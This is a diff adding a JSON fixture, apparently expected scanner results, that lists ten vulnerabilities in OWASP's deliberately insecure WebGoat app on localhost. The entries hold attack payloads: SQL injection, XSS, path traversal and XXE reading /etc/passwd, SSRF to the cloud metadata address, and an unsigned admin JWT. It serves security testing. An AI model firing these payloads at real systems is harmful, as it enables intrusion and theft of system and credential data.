@@ -1,0 +1,127 @@
+{
+  "application": "WebGoat",
+  "version": "v8.0.0",
+  "description": "WebGoat is a deliberately insecure web application maintained by OWASP",
+  "vulnerabilities": [
+    {
+      "id": "WEBGOAT-001",
+      "type": "SQL Injection",
+      "subtype": "error-based",
+      "url": "http://localhost:8080/WebGoat/SqlInjection/attack",
+      "parameter": "username",
+      "payload": "' OR 1=1--",
+      "severity": "high",
+      "cwe": "CWE-89",
+      "exploitable": true,
+      "evidence": "SQL error in response"
+    },
+    {
+      "id": "WEBGOAT-002",
+      "type": "XSS",
+      "subtype": "reflected",
+      "url": "http://localhost:8080/WebGoat/CrossSiteScripting/attack",
+      "parameter": "username",
+      "payload": "<script>alert(1)</script>",
+      "severity": "medium",
+      "cwe": "CWE-79",
+      "exploitable": true,
+      "evidence": "Payload reflected in response"
+    },
+    {
+      "id": "WEBGOAT-003",
+      "type": "Path Traversal",
+      "subtype": "unix",
+      "url": "http://localhost:8080/WebGoat/PathTraversal/attack",
+      "parameter": "file",
+      "payload": "../../../etc/passwd",
+      "severity": "high",
+      "cwe": "CWE-22",
+      "exploitable": true,
+      "evidence": "File content exposed"
+    },
+    {
+      "id": "WEBGOAT-004",
+      "type": "CSRF",
+      "subtype": "token-bypass",
+      "url": "http://localhost:8080/WebGoat/csrf/attack",
+      "parameter": "password",
+      "payload": "newpassword",
+      "severity": "medium",
+      "cwe": "CWE-352",
+      "exploitable": true,
+      "evidence": "Password changed without CSRF token"
+    },
+    {
+      "id": "WEBGOAT-005",
+      "type": "XXE",
+      "subtype": "file-read",
+      "url": "http://localhost:8080/WebGoat/xxe/attack",
+      "parameter": "xml",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>",
+      "severity": "high",
+      "cwe": "CWE-611",
+      "exploitable": true,
+      "evidence": "File content via XXE"
+    },
+    {
+      "id": "WEBGOAT-006",
+      "type": "Deserialization",
+      "subtype": "java",
+      "url": "http://localhost:8080/WebGoat/deserialization/attack",
+      "parameter": "object",
+      "payload": "rO0ABXNyABdqYXZhLnV0aWwuU2VyaWFsaXphdGlvbgAAAAAAAAAAAwAAeHI...",
+      "severity": "high",
+      "cwe": "CWE-502",
+      "exploitable": true,
+      "evidence": "Remote code execution via deserialization"
+    },
+    {
+      "id": "WEBGOAT-007",
+      "type": "SSRF",
+      "subtype": "HTTP",
+      "url": "http://localhost:8080/WebGoat/ssrf/attack",
+      "parameter": "url",
+      "payload": "http://169.254.169.254/latest/meta-data/",
+      "severity": "high",
+      "cwe": "CWE-918",
+      "exploitable": true,
+      "evidence": "Internal network access"
+    },
+    {
+      "id": "WEBGOAT-008",
+      "type": "JWT",
+      "subtype": "algorithm-confusion",
+      "url": "http://localhost:8080/WebGoat/jwt/attack",
+      "parameter": "token",
+      "payload": "eyJhbGciOiJub25lIn0.eyJ1c2VyIjoiYWRtaW4ifQ.",
+      "severity": "high",
+      "cwe": "CWE-347",
+      "exploitable": true,
+      "evidence": "JWT with 'none' algorithm"
+    },
+    {
+      "id": "WEBGOAT-009",
+      "type": "IDOR",
+      "subtype": "direct-access",
+      "url": "http://localhost:8080/WebGoat/idor/attack",
+      "parameter": "userId",
+      "payload": "1234",
+      "severity": "high",
+      "cwe": "CWE-639",
+      "exploitable": true,
+      "evidence": "Access another user's data"
+    },
+    {
+      "id": "WEBGOAT-010",
+      "type": "Race Condition",
+      "subtype": "TOCTOU",
+      "url": "http://localhost:8080/WebGoat/racecondition/attack",
+      "parameter": "purchase",
+      "payload": "item_id=1",
+      "severity": "high",
+      "cwe": "CWE-367",
+      "exploitable": true,
+      "evidence": "Race condition allows purchase manipulation"
+    }
+  ]
+}
